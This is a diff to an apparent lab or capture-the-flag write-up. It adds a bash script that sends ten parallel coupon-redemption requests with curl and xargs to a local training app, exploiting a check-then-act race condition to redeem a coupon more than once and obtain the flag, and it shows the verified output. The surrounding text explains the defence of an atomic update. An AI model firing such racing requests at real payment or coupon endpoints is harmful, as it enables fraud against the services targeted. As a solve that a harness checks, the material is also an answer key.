@@ -137,6 +137,40 @@ $ python3 solves/s30_race.py
 
 **Why it works:** The check and the update aren't atomic. The defence is to make them one operation: a lock around the critical section, or a database statement such as `UPDATE coupons SET used=1 WHERE code=? AND used=0` followed by checking that exactly one row changed.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s30 -->
+_File: `challenges/web/scripts/lab/solves/s30_race.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 30 Race condition from a Kali terminal: fire 10 redeem requests at once with xargs -P (or curl --parallel).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+curl -s -X POST $T/race/reset >/dev/null
+echo "[*] sequential: $(curl -s -X POST -d code=WELCOME10 $T/race/redeem) / $(curl -s -X POST -d code=WELCOME10 $T/race/redeem)"
+curl -s -X POST $T/race/reset >/dev/null
+seq 10 | xargs -P 10 -I{} curl -s -o /dev/null -w '%{http_code}\n' -X POST -d code=WELCOME10 $T/race/redeem | sort | uniq -c
+curl -s $T/race/buy-flag | tee /tmp/wk/w30; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w30 | head -1)"
+```
+<!-- END demo-kali s30 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s30 -->
+```text
+$ bash solves/s30_race.sh
+[*] sequential: {"balance":10} / {"error":"already redeemed"}
+     10 200
+{"flag":"FLAG{check_then_act_is_racy}"}
+
+[+] FLAG: FLAG{check_then_act_is_racy}
+```
+<!-- END demo-kali-output s30 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
